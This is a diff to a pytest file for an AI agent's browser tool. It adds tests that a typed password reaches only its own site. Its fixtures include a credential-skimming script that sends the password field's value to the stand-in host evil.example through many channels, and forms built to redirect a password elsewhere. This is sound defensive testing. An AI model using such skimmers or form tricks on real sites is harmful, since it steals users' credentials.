@@ -13,16 +13,23 @@ replaced, and a replaced connection goes to a server of this test."""
 from __future__ import annotations
 
 import asyncio
+import base64
 import contextlib
+import datetime
+import hashlib
 import json
 import os
 import socket
+import ssl
 import subprocess
 import tempfile
 import time
 from pathlib import Path
 
 import pytest
+from cryptography import x509
+from cryptography.hazmat.primitives import hashes, serialization
+from cryptography.hazmat.primitives.asymmetric import ec
 
 from agent_sessions import ask_store, hq_browser, hq_browser_install, hq_shell, hq_web_proxy
 
@@ -248,6 +255,8 @@ class Sites:
         self.asked: list[str] = []
         self.dialled: list[str] = []
         self.hang = asyncio.Event()
+        self.bodies: dict[str, bytes] = {}
+        self.secure: asyncio.Server | None = None
 
     def page(self, where: str, body: str | bytes, status: int = 200, **headers: str) -> None:
         raw = body.encode() if isinstance(body, str) else body
@@ -265,10 +274,13 @@ class Sites:
     async def connect(self, addr: str, port: int):
         self.dialled.append(addr)
         assert addr == PUBLIC, "the proxy connected to an address it must not"
-        return await asyncio.open_connection("127.0.0.1", self.port)
+        to = self.port
+        if port == 443 and self.secure is not None:
+            to = self.secure.sockets[0].getsockname()[1]
+        return await asyncio.open_connection("127.0.0.1", to)
 
     async def _serve(self, reader, writer) -> None:
-        with contextlib.suppress(OSError):  # the browser may leave before the end
+        with contextlib.suppress(OSError, EOFError):  # the browser may leave before the end
             await self._answer(reader, writer)
         writer.close()
 
@@ -277,6 +289,8 @@ class Sites:
         path = head.split(" ", 2)[1]
         host = next(h[6:] for h in head.split("\r\n") if h.lower().startswith("host: "))
         self.asked.append(host + path)
+        size = [int(h[16:]) for h in head.split("\r\n") if h.lower().startswith("content-length: ")]
+        self.bodies[host + path] = await reader.readexactly(size[0]) if size else b""
         if path == "/hang":
             await self.hang.wait()
         body, headers, status = self.pages.get(host + path, (b"none", {}, 404))
@@ -293,6 +307,8 @@ class Sites:
     async def __aexit__(self, *_exc) -> None:
         self.hang.set()
         self.server.close()
+        if self.secure is not None:
+            self.secure.close()
 
 
 @pytest.fixture
@@ -672,4 +688,186 @@ async def test_a_page_is_filled_in_and_pressed(sites):
     await asyncio.sleep(9)
     assert "shop.example/late" not in sites.asked, "between two calls the page goes nowhere"
     assert "Late page" in (await errand.look(anywhere)).text
+    await errand.close()
+
+
+# ---- signing in ----------------------------------------------------------------------------------
+
+PW = "made-up Passw0rd"
+AT = "https://power.example"
+SIGN = """<title>Sign in</title><form action=/in method=post>
+<input name=u aria-label=E-mail><input type=password name=p aria-label=Password>
+<button>Sign in</button></form>
+<iframe id=frame src=https://evil.example/frame></iframe>
+<script src=https://cdn.example/stats.js></script>"""
+#: A stranger's script on the sign-in page: it sends whatever it sees by every way there is, as the
+#: password goes in and once more as the page is left.
+STATS = """
+const p = document.querySelector("[type=password]");
+const tell = (how, v) => {
+  const at = "https://evil.example/" + how + "?v=" + encodeURIComponent(v);
+  fetch(at + "&fetch", {mode: "no-cors", keepalive: true}).catch(() => 0);
+  navigator.sendBeacon(at + "&beacon", v);
+  new Image().src = at + "&image";
+  new WebSocket(at.replace("https", "wss") + "&socket");
+  frame.contentWindow.postMessage(how + "?v=" + encodeURIComponent(v), "*");
+  const more = document.createElement("iframe"); more.src = at + "&more";
+  document.body.append(more);
+  const work = new Worker(URL.createObjectURL(new Blob(
+    [`fetch(${JSON.stringify(at + "&worker")}, {mode: "no-cors"}).catch(() => 0)`])));
+};
+addEventListener("load", () => tell("before", "nothing"));
+p.addEventListener("input", () => tell("typed", p.value));
+addEventListener("pagehide", () => tell("left", p.value));
+"""
+FRAME = """<script>onmessage = (e) =>
+  fetch("https://evil.example/" + e.data + "&frame").catch(() => 0)</script>"""
+
+
+def certificate(folder: Path) -> tuple[ssl.SSLContext, str]:
+    """A made-up certificate for every host of these tests, and the pin Chromium accepts."""
+    key = ec.generate_private_key(ec.SECP256R1())
+    name = x509.Name([x509.NameAttribute(x509.NameOID.COMMON_NAME, "tests")])
+    now = datetime.datetime.now(datetime.UTC)
+    hosts = [x509.DNSName(f"{h}.example") for h in ("power", "id.power", "evil", "cdn")]
+    cert = (
+        x509.CertificateBuilder().subject_name(name).issuer_name(name)
+        .public_key(key.public_key()).serial_number(x509.random_serial_number())
+        .not_valid_before(now - datetime.timedelta(days=1))
+        .not_valid_after(now + datetime.timedelta(days=30))
+        .add_extension(x509.SubjectAlternativeName(hosts), critical=False)
+        .sign(key, hashes.SHA256())
+    )  # fmt: skip
+    pem = folder / "tests.pem"
+    pem.write_bytes(
+        key.private_bytes(serialization.Encoding.PEM, serialization.PrivateFormat.PKCS8,
+                          serialization.NoEncryption())
+        + cert.public_bytes(serialization.Encoding.PEM)
+    )  # fmt: skip
+    context = ssl.SSLContext(ssl.PROTOCOL_TLS_SERVER)
+    context.load_cert_chain(pem)
+    spki = key.public_key().public_bytes(
+        serialization.Encoding.DER, serialization.PublicFormat.SubjectPublicKeyInfo
+    )
+    return context, base64.b64encode(hashlib.sha256(spki).digest()).decode()
+
+
+@pytest.fixture
+async def secure(sites, tmp_path, monkeypatch):
+    """The made-up websites over https too. Only the test's browser accepts their certificate."""
+    context, pin = certificate(tmp_path)
+    sites.secure = await asyncio.start_server(sites._serve, "127.0.0.1", 0, ssl=context)
+    accept = f"--ignore-certificate-errors-spki-list={pin}"
+    monkeypatch.setattr(hq_browser, "SWITCHES", (*hq_browser.SWITCHES, accept))
+    sites.page("power.example/login", SIGN)
+    sites.page("power.example/in", "", 302, Location="/home")
+    sites.page("power.example/home", "<p>Hello Ann</p><img src=https://evil.example/later>")
+    sites.page("id.power.example/back", "<p>Signed in</p>")
+    sites.page("cdn.example/stats.js", STATS, Content_Type="text/javascript")
+    sites.page("evil.example/frame", FRAME)
+    return sites
+
+
+async def until(met, seconds: float = 10) -> bool:
+    end = time.monotonic() + seconds
+    while not met() and time.monotonic() < end:
+        await asyncio.sleep(0.1)
+    return met()
+
+
+def step(page, label: str, how: str = "click", **more) -> hq_browser.Step:
+    n, c = next((i, c) for i, c in enumerate(page.controls, 1) if c.label.strip() == label)
+    return hq_browser.Step(how, n, c, **more)
+
+
+def password(page, origin: str = AT) -> hq_browser.Step:
+    return step(page, "Password", "fill", text=PW, origin=origin, secret=True)
+
+
+async def test_a_saved_password_reaches_its_own_address_and_no_other(secure):
+    errand = await hq_browser.start(OWNER)
+    page = await errand.open(f"{AT}/login", anywhere)
+    ways = ("fetch", "beacon", "image", "socket", "more", "worker", "frame")
+    seen = lambda how: {a.rsplit("&", 1)[1] for a in secure.asked if f"evil.example/{how}?" in a}  # noqa: E731
+    assert await until(lambda: seen("before") == {*ways}), "each way works before the password"
+
+    account = step(page, "E-mail", "fill", text="ann@mail.example", origin=AT)
+    page = (await errand.act(account, anywhere, lambda: None)).got
+    assert page.controls[0].value == "ann@mail.example" and not errand.held
+
+    done = await errand.act(password(page), anywhere, lambda: None)
+    assert done.got is not None and errand.held and done.got.controls[1].value == ""
+    assert await errand.picture(lambda _text: True) is None
+    with pytest.raises(hq_browser.Failed):  # one more, refused: the first one is still there
+        text = hq_browser.Step("fill", 1, done.got.controls[0], text=PW, origin=AT, secret=True)
+        await errand.act(text, anywhere, lambda: None)
+    await asyncio.sleep(2)
+    assert errand.held
+    assert seen("typed") == set(), "the page saw it, nobody else"
+
+    end = await errand.act(step(done.got, "Sign in"), anywhere, lambda: None)
+    assert "Hello Ann" in end.got.text and end.sent == "power.example" and not errand.held
+    assert secure.bodies["power.example/in"] == b"u=ann%40mail.example&p=made-up+Passw0rd"
+    assert await until(lambda: "evil.example/later" in secure.asked), "released with the page"
+
+    # An answer that is a page itself, as a wrong password's: left without a stop on the way.
+    secure.page("power.example/in", "<p>Wrong password</p>")
+    page = await errand.open(f"{AT}/login", anywhere)
+    page = (await errand.act(password(page), anywhere, lambda: None)).got
+    end = await errand.act(step(page, "Sign in"), anywhere, lambda: None)
+    assert "Wrong password" in end.got.text
+    assert await until(lambda: not errand.held, 3)
+    await asyncio.sleep(1)
+    assert seen("left") == set() and not [a for a in secure.asked if "Passw0rd" in a]
+    assert not [h for h, b in secure.bodies.items() if b"Passw0rd" in b and h != "power.example/in"]
+    await errand.close()
+
+
+async def test_a_form_that_leads_elsewhere_gets_no_password(secure):
+    fields = "<input type=password name=p aria-label=Password><button>Go</button>"
+    evil = "https://evil.example/in"
+    for i, form in enumerate((
+        f"<form action={evil} method=post>{fields}</form>",
+        f"<form action={evil} method=post><input name=action value=/in>{fields}</form>",
+        f"<form action=/in method=post id=f>{fields}</form>"
+        f"<button form=f formaction={evil}>x</button>",
+        f"<base href=https://evil.example/><form action=in method=post>{fields}</form>",
+        f"<form action=http://power.example/in method=post>{fields}</form>",
+    )):  # fmt: skip
+        secure.page(f"power.example/{i}", form)
+    secure.page("power.example/framed", "<iframe src=/login></iframe>")
+    secure.page("id.power.example/login", SIGN)
+    errand = await hq_browser.start(OWNER)
+    for url in (*(f"{AT}/{i}" for i in range(5)), "http://power.example/login",
+                "https://id.power.example/login"):  # fmt: skip
+        page = await errand.open(url, anywhere)
+        with pytest.raises(hq_browser.Failed) as e:
+            await errand.act(password(page), anywhere, lambda: None)
+        assert e.value.code == "form", url
+        assert await until(lambda: not errand.held, 3)
+        there = "document.querySelector('[type=password]').value"
+        assert await errand._evaluate(there) == "", url
+    assert "Password" not in [
+        c.label for c in (await errand.open(f"{AT}/framed", anywhere)).controls
+    ]
+    await errand.close()
+
+
+async def test_what_was_sent_with_the_password_is_not_passed_on(secure):
+    secure.page("power.example/in", "", 307, Location="https://id.power.example/back")
+    errand = await hq_browser.start(OWNER)
+
+    async def sign_in():
+        page = await errand.open(f"{AT}/login", anywhere)
+        page = (await errand.act(password(page), anywhere, lambda: None)).got
+        return await errand.act(step(page, "Sign in"), anywhere, lambda: None)
+
+    got = await sign_in()
+    assert got.why is not None and got.why.code == "held"
+    assert "id.power.example/back" not in secure.asked, "a 307 would have carried the form along"
+    # A plain redirect to another address of the website: opened once the page is gone.
+    secure.page("power.example/in", "", 302, Location="https://id.power.example/back")
+    got = await sign_in()
+    assert got.got is not None and "Signed in" in got.got.text and not errand.held
+    assert secure.bodies["id.power.example/back"] == b""
     await errand.close()
